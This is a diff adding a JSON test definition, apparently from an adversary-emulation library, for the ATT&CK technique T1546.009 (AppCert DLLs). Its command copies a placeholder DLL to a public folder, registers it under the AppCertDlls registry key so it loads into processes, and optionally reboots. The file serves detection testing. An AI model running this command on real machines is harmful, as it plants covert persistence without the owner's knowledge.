@@ -1,0 +1,13 @@
+{
+  "ID": "T1546.009",
+  "Title": "Event Triggered Execution: AppCert DLLs",
+  "Description": "This technique achieves persistence by registering a malicious DLL in the AppCertDlls registry key so that it is loaded into every process that calls the Win32 process creation APIs.",
+  "atomic_tests": [
+    {
+      "title": "Create registry persistence via AppCert DLL",
+      "auto_generated_guid": "a5ad6104-5bab-4c43-b295-b4c44c7c6b05",
+      "description": "Copies a test DLL to a public location and adds it as an AtomicTest value under the AppCertDlls registry key so it loads into multiple processes after reboot.",
+      "command": "Copy-Item \"#{dll_path}\" C:\\Users\\Public\\AtomicTest.dll -Force\nreg add \"HKEY_LOCAL_MACHINE\\System\\CurrentControlSet\\Control\\Session Manager\\AppCertDlls\" /v \"AtomicTest\" /t REG_EXPAND_SZ /d \"C:\\Users\\Public\\AtomicTest.dll\" /f\nif(#{reboot}){Restart-Computer} \n"
+    }
+  ]
+}
